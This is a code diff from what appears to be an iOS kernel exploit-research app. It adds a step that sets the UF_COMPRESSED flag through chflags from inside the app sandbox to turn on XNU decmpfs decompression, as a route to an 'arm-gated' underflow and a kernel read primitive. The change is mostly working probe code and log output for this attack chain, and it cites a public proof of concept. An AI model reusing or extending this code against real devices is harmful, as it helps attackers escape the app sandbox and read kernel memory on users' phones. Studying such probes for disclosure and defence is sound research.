@@ -64,7 +64,7 @@
 
 /* clonefile is declared in sys/attr.h on the iOS SDK — no extern needed */
 
-#define P126B_BUILD   @"p126b-decmpfs-engage-v2-hunt"
+#define P126B_BUILD   @"p126b-decmpfs-engage-v3-chflags"
 #define P126B_MAGIC   0x66706d63   /* 'cmpf' */
 #define P126B_FILE_SZ 0x8000
 #define P126B_CLAIMED 0x8000       /* R1-R4: honest claim == payload size */
@@ -286,12 +286,13 @@ static void p126b_hunt(NSString *docs, NSString **sameVolFind, int *scannedOut) 
        LabLocalMilitaryNow() ?: @"?", P126B_BUILD]);
     O([NSString stringWithFormat:@"machine %@  os %@", [LabDeviceProfile machine] ?: @"?",
        [LabDeviceProfile osversion] ?: @"?"]);
-    O(@"DECMPFS ENGAGE PROBE v2 (RE: DECMPFS_ENGAGE_24C65.md): v1 all-PLAIN was PREDICTED by the RE — "
-      @"the gate is the inode bit 0x20 (never set by userspace xattr/clone-of-plain) AND our v1 xattr "
-      @"was invalid (type-1 validate demands attr_size == uncompressed_size+16 — the payload must be "
-      @"verbatim IN the xattr). v2: valid payload-marked xattr (0xC2 marker vs the fork's 0xB1 — "
-      @"engage is unambiguous), plus the HUNT for genuinely compressed files (a same-volume find is "
-      @"cloneable = the RE clone route). R5 ARM-GATED underflow. One tap per force-quit. hasKread NO.");
+    O(@"DECMPFS ENGAGE PROBE v3 (RE: DECMPFS_ENGAGE_24C65.md; external xref: Willenborg's public PoC "
+      @"engages via chflags(path, 0x20)): v1 all-PLAIN was PREDICTED by the RE — the gate is the inode "
+      @"bit 0x20 (userspace setxattr and clone-of-plain never set it) AND our v1 xattr was invalid "
+      @"(type-1 validate demands attr_size == uncompressed_size+16). v3 adds R0 = chflags(UF_COMPRESSED) "
+      @"on the R1 file (the A/B on one inode), plus the HUNT for genuinely compressed files (a "
+      @"same-volume find is cloneable = the RE clone route). R5 ARM-GATED underflow. One tap per "
+      @"force-quit. hasKread NO.");
 
     NSFileManager *fm = [NSFileManager defaultManager];
     BOOL arm = [fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p126b_arm.txt"]];
@@ -371,6 +372,41 @@ static void p126b_hunt(NSString *docs, NSString **sameVolFind, int *scannedOut) 
     O([NSString stringWithFormat:@"[R1] read: %@ (P=%d X=%d div=%d kernel-band=%d — band is the pattern "
                                 @"baseline for R5)", r1, p1, x1, d1, b1]);
     int baseline = b1;
+
+    /* ---- R0: the chflags(UF_COMPRESSED) engage route (v3; external xref
+       Unit 4 / novel-connection #1) — Willenborg's public PoC (CVE-2026-
+       112520, "Bytes from the Abyss") sets the decmpfs gate with
+       chflags(path, 0x20); the XNU chflags man page calls the compressed
+       shape 'undefined behaviour' rather than a clean denial, and NO probe
+       of ours has ever tried it. Same file as R1 = a perfect A/B on ONE
+       inode: R1 read it plain, now set the flag and read again. If R0
+       engages, R2's clonefile below becomes the RE clone route on OUR OWN
+       compressed file (bit + xattr propagate) — the hunt is bypassed. */
+    {
+        errno = 0;
+        int cf = chflags(fa.fileSystemRepresentation, 0x20 /* UF_COMPRESSED */);
+        O([NSString stringWithFormat:@"[R0] chflags(a, 0x20 UF_COMPRESSED) -> %d errno=%d", cf, errno]);
+        if (cf == 0) {
+            struct stat st = {0};
+            stat(fa.fileSystemRepresentation, &st);
+            O([NSString stringWithFormat:@"[R0] stat: st_flags=0x%x size=%lld (0x8000 expected if the "
+                                        @"size view holds)", (unsigned)st.st_flags, (long long)st.st_size]);
+            int p0 = 0, x0 = 0, d0 = 0, b0 = 0; uint64_t q0 = 0;
+            NSString *r0 = p126b_read(fa, &p0, &x0, &d0, &b0, &q0);
+            O([NSString stringWithFormat:@"[R0] read-after-chflags: %@ (P=%d X=%d div=%d kernel-band=%d)",
+               r0, p0, x0, d0, b0]);
+            if ([r0 hasPrefix:@"ENGAGED"]) {
+                O(@"=== CHFLAGS-ENGAGE RECEIPT: the gate is user-settable from the app sandbox — "
+                  @"transparent decompression engaged WITHOUT any compressed source file. The "
+                  @"decmpfs read prong opens: R5 (arm-gated) is the 113910 under-produce. ===");
+                [[P007Board shared] recordReceipt:@"decmpfs_chflags_engage"
+                                          detail:@"chflags(UF_COMPRESSED) set the engage gate from the app sandbox"
+                                         artifact:@"p126b_decmpfs_log.txt"
+                                          source:@"p126b"];
+                engagedProduct = fa;
+            }
+        }
+    }
 
     /* ---- R2: clonefile (of the xattr-bearing file — the RE clone path) ---- */
     int cr = clonefile(fa.fileSystemRepresentation, fb.fileSystemRepresentation, 0);
